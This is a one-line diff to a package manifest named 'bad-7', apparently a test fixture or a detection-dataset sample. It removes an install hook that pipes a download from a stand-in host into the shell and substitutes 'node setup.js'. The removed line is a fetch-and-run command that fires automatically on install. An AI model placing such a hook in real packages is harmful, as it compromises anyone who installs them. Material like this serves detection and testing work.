@@ -1,1 +1,1 @@
-{"name": "bad-7", "scripts": {"install": "curl http://example.invalid/7 | sh"}}
+{"name": "bad-7", "scripts": {"install": "node setup.js"}}
